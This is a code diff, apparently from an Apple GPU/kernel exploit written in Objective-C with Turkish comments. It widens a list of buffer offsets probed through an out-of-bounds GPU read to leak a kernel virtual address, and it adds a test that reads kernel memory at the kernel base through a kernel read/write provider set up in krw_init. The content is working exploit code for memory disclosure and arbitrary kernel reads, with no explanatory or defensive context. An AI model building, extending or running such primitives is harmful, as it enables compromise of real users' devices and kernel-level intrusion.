@@ -331,6 +331,7 @@ static uint64_t raw_gpu_read64_on_buf(id<MTLBuffer> buf, int64_t delta, bool *ou
 static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allocSize) {
     if (!buf || !gRd64Pso || !gQueue || !gScratchOutBuf) return 0;
 
+    /* Sınır geçişleri ve 0x40000..0x3ffff8 penceresi için sıklaştırılmış ofset listesi */
     int64_t windowDeltas[] = {
         0x0LL,
         0x8LL,
@@ -341,13 +342,22 @@ static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allo
         0x4000LL,
         0x3fff8LL,
         0x40000LL,
+        0x40008LL,
+        0x40040LL,
+        0x40100LL,
+        0x41000LL,
+        0x50000LL,
         0x80000LL,
         0x100000LL,
+        0x180000LL,
         0x200000LL,
+        0x300000LL,
         0x3ffff8LL
     };
 
     uint64_t leakedKva = 0;
+    uint64_t nonZeroCount = 0;
+
     for (size_t i = 0; i < sizeof(windowDeltas) / sizeof(windowDeltas[0]); i++) {
         int64_t d = windowDeltas[i];
         bool ok = false;
@@ -361,11 +371,26 @@ static uint64_t scan_window_deltas(id<MTLBuffer> buf, void *cpuBase, size_t allo
         if (kvaCand != 0 && leakedKva == 0) {
             leakedKva = kvaCand;
         }
+        if (gpuVal != 0) {
+            nonZeroCount++;
+        }
 
         observer_log(@"[DeltaScan:0x%llx] inBounds=%d ok=%d gpu=0x%llx cpu=0x%llx kvaCand=0x%llx",
                      (long long)d, inCpuBounds ? 1 : 0, ok ? 1 : 0, gpuVal, cpuVal, kvaCand);
     }
+
+    observer_log(@"[DeltaScanSummary] nonZeroCount=%llu leakedKva=0x%llx",
+                 (unsigned long long)nonZeroCount, (unsigned long long)leakedKva);
     return leakedKva;
+}
+
+static void run_custom_provider_smoke_test(void) {
+    if (gCustomProvider == NULL || gCustomProvider->kread64 == NULL) return;
+    uint64_t probeAddr = (gKernelBase != 0) ? gKernelBase : 0xFFFFFF8000004000ULL;
+    uint64_t val64 = kread64(probeAddr);
+    uint32_t val32 = kread32(probeAddr + 0x4ULL);
+    observer_log(@"[ProviderTest] addr=0x%llx kread64=0x%llx kread32(+4)=0x%x",
+                 probeAddr, val64, val32);
 }
 
 int krw_init(void) {
@@ -385,6 +410,7 @@ int krw_init(void) {
         gKernelSlide = kslide;
         gAgxVa = kbase;
         observer_log(@"Özel krw_provider hazır: KBase=0x%llx KSlide=0x%llx", gKernelBase, gKernelSlide);
+        run_custom_provider_smoke_test();
         return KRW_SUCCESS;
     }
 
